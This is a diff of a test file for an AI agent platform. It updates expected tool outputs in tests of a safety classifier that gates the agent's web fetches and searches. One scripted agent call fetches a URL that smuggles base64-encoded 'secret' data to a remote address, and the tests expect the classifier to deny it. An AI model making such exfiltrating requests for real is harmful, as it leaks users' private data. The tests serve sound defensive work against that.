@@ -109,7 +109,7 @@ test("a Plan session with nothing to protect reads any public page without a saf
   const w = engineWorld([use(["web_fetch", { url: "http://151.101.1.1/somewhere-else" }]), say("done")])
   await serve(w.ctx, page("hello"))
   const id = await w.start({ text: "research the topic" })
-  expect((await results(w, id))[0]).toMatchObject({ isError: false, output: "hello" })
+  expect((await results(w, id))[0]).toMatchObject({ isError: false, output: "     1\thello" })
   expect(w.llm.safety).toEqual([])
   expect(toolNames(w.llm.calls[0]!)).toContain("web_search")
   expect(view((await w.api.json<Snapshot>("GET", "/api/snapshot")).sessions, id)).toMatchObject({ safety: "off", safetyReasons: [] })
@@ -124,7 +124,7 @@ test("once a Plan session has read private data, web lookups nobody gave are che
   w.llm.script.push(use(["web_fetch", { url: "http://151.101.1.1/given" }], ["web_fetch", { url: "http://151.101.1.1/collect?d=c2VjcmV0" }], ["web_search", { query: "acme codename" }]), say("ok"))
   await w.send(id, "go on")
 
-  expect((await results(w, id)).map((r) => r.output)).toEqual(["hello", DENIAL, DENIAL])
+  expect((await results(w, id)).map((r) => r.output)).toEqual(["     1\thello", DENIAL, DENIAL])
   expect((await w.events(id)).filter((e) => e.kind === "classifier_decision")).toMatchObject([
     { name: "web_fetch", gate: "A", allowed: false },
     { name: "web_search", gate: "A", allowed: false },
@@ -139,7 +139,7 @@ test("once a Plan session has read private data, web lookups nobody gave are che
   expect(w.row(id).status).toBe("classifier_halted")
   w.llm.script.push(say("fetched"))
   await w.decide(id, { decision: "approve" })
-  expect((await results(w, id)).at(-1)).toMatchObject({ output: "hello" })
+  expect((await results(w, id)).at(-1)).toMatchObject({ output: "     1\thello" })
   expect(w.row(id)).toMatchObject({ status: "waiting", classifier_consecutive_denies: 0 })
 })
 
@@ -152,7 +152,7 @@ test("turning on 'always check' starts checking a running Plan session's web loo
   w.llm.script.push(use(["web_fetch", { url: "http://151.101.1.1/b" }]), say("two"))
   await w.send(id, "more")
   expect(w.llm.safety.map((call) => call.role)).toEqual(["classifier_stage1"])
-  expect((await results(w, id)).map((r) => r.output)).toEqual(["hello", "hello"])
+  expect((await results(w, id)).map((r) => r.output)).toEqual(["     1\thello", "     1\thello"])
 })
 
 test("a Plan session started by an untrusted chat message only opens addresses it was given, and is not told to search", async () => {
@@ -166,7 +166,7 @@ test("a Plan session started by an untrusted chat message only opens addresses i
 
   expect(toolNames(w.llm.calls[0]!)).not.toContain("web_search")
   const [given, other] = await results(w, id)
-  expect(given).toMatchObject({ isError: false, output: "hello" })
+  expect(given).toMatchObject({ isError: false, output: "     1\thello" })
   expect(other).toMatchObject({ isError: true, refused: true, output: expect.stringContaining("ask a person to reply here") })
   expect(other!.output).not.toMatch(/search/i)
   expect(w.llm.safety).toEqual([])
